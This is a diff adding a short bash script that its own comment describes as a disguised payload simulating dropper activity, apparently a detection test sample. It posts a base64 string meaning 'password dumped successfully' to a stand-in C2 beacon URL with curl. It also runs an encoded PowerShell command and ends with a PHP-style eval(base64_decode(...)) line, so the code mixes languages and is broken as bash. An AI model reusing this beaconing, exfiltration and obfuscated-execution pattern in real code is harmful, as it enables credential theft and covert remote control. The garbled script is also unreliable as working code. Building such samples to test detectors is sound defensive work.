@@ -1,0 +1,7 @@
+#!/bin/bash
+# Disguised payload simulating dropper activity
+TARGET_C2="http://198.51.100.45:8080/beacon"
+ENCODED="cGFzc3dvcmRfZHVtcGVkX3N1Y2Nlc3NmdWxseQ=="
+curl -s $TARGET_C2 -d "$ENCODED"
+powershell.exe -enc JABhID0AIAAnAG0AaQBtAGkAawBhAHQAegAnAA==
+eval(base64_decode($payload))
